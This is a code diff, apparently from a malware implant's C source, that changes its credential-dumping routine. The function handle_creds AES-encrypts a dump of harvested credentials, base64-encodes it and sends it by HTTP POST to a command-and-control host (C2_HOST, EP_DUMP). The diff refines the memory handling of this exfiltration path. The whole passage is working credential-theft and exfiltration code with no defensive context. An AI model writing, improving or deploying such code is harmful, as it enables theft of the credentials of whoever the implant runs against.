@@ -207,19 +207,47 @@ static void handle_creds(char *output, size_t output_size)
         return;
     }
 
-    /* Encrypt and POST to /dump */
-    char encrypted_b64[MAX_ENCRYPTED_LEN];
-    if (encrypt_for_send(dump_buf, dump_size, encrypted_b64, sizeof(encrypted_b64)) != 0) {
+    /* Encrypt: AES adds IV(16) + padding(up to 16) */
+    size_t enc_buf_size = dump_size + AES_IV_SIZE + 16;
+    unsigned char *enc_buf = (unsigned char *)malloc(enc_buf_size);
+    if (!enc_buf) {
+        free(dump_buf);
+        strncpy(output, "creds: malloc (encrypt) failed", output_size - 1);
+        return;
+    }
+
+    size_t enc_len = 0;
+    if (crypto_aes_encrypt(g_state.session_key, dump_buf, dump_size,
+                           enc_buf, &enc_len) != 0) {
+        free(enc_buf);
         free(dump_buf);
         strncpy(output, "creds: encrypt failed", output_size - 1);
         return;
     }
+    free(dump_buf);
+
+    /* Base64 encode: ~4/3 of enc_len */
+    size_t b64_size = (enc_len * 4 / 3) + 64;
+    char *b64_buf = (char *)malloc(b64_size);
+    if (!b64_buf) {
+        free(enc_buf);
+        strncpy(output, "creds: malloc (base64) failed", output_size - 1);
+        return;
+    }
+
+    if (crypto_base64_encode(enc_buf, enc_len, b64_buf, b64_size) != 0) {
+        free(b64_buf);
+        free(enc_buf);
+        strncpy(output, "creds: base64 encode failed", output_size - 1);
+        return;
+    }
+    free(enc_buf);
 
     char post_resp[256];
     long resp_len = http_post(C2_HOST, C2_PORT, EP_DUMP,
-                              encrypted_b64, post_resp, sizeof(post_resp));
+                              b64_buf, post_resp, sizeof(post_resp));
 
-    free(dump_buf);
+    free(b64_buf);
 
     if (resp_len > 0) {
         snprintf(output, output_size,
